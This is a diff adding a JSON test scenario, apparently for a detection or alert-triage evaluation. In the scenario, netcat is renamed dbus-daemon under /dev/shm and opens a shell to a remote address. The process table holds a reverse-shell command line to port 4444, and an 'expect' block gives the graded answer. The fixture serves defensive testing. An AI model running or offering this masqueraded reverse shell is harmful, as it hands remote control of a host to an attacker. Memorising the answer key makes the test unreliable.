@@ -1,0 +1,36 @@
+{
+  "name": "m06-renamed-netcat",
+  "description": "netcat copied to /dev/shm and renamed dbus-daemon serves a shell to a remote address. The hash IS known, but as nc.openbsd: a known binary under a false name is still malicious.",
+  "label": "malicious",
+  "alerts": [
+    {"time": "2026-12-08T22:10:30.900Z", "kind": "novel_exec", "score": 4, "signals": ["new_binary", "suspicious_path", "new_lineage"],
+     "pid": 9033, "ppid": 9020, "uid": 1000, "parent": "bash", "comm": "dbus-daemon", "path": "/dev/shm/dbus-daemon",
+     "message": "novel exec: bash -> /dev/shm/dbus-daemon"},
+    {"time": "2026-12-08T22:10:31.120Z", "kind": "novel_connect", "score": 7, "signals": ["new_dest_port", "after_novel_exec"],
+     "pid": 9033, "uid": 1000, "root_pid": 9033, "comm": "dbus-daemon", "dest": "203.0.113.50:4444", "root_path": "/dev/shm/dbus-daemon",
+     "message": "novel connect: dbus-daemon -> 203.0.113.50:4444"}
+  ],
+  "host": {
+    "processes": {
+      "9033": {"ppid": 9020, "name": "dbus-daemon", "state": "S (sleeping)", "uid": "1000",
+               "cmdline": "/dev/shm/dbus-daemon -e /bin/sh 203.0.113.50 4444", "exe": "/dev/shm/dbus-daemon"},
+      "9020": {"ppid": 9001, "name": "bash", "state": "S (sleeping)", "uid": "1000", "cmdline": "-bash", "exe": "/usr/bin/bash", "children": "9033"},
+      "9001": {"ppid": 1050, "name": "sshd", "state": "S (sleeping)", "uid": "1000", "cmdline": "sshd: dev@pts/2", "exe": "/usr/sbin/sshd"},
+      "1050": {"ppid": 1, "name": "sshd", "state": "S (sleeping)", "uid": "0", "cmdline": "sshd: /usr/sbin/sshd -D [listener]", "exe": "/usr/sbin/sshd"},
+      "1": {"ppid": 0, "name": "systemd", "state": "S (sleeping)", "uid": "0", "cmdline": "/sbin/init", "exe": "/usr/lib/systemd/systemd"}
+    },
+    "files": {
+      "/dev/shm/dbus-daemon": {"kind": "file", "perm": "0755", "size": 35248, "mtime": "2026-12-08T22:10:28Z", "uid": 1000, "gid": 1000,
+                               "sha256": "a53cbf738270532735e0996068b39df80e6310fc32af2ac21cdd88fb3f93ecd6"}
+    },
+    "known_hashes": {
+      "a53cbf738270532735e0996068b39df80e6310fc32af2ac21cdd88fb3f93ecd6": "/usr/bin/nc.openbsd (netcat-openbsd 1.226-1ubuntu2)",
+      "812a5becdfcbeb42a6ca20dc5119c19777a4fac722d4ba6083331998ca4d39ad": "/usr/bin/dash (dash 0.5.12-6ubuntu5)"
+    }
+  },
+  "expect": {
+    "severity": ["high", "critical"],
+    "running": [{"pid": 9033, "running": true}],
+    "cite_hashes": ["a53cbf738270532735e0996068b39df80e6310fc32af2ac21cdd88fb3f93ecd6"]
+  }
+}
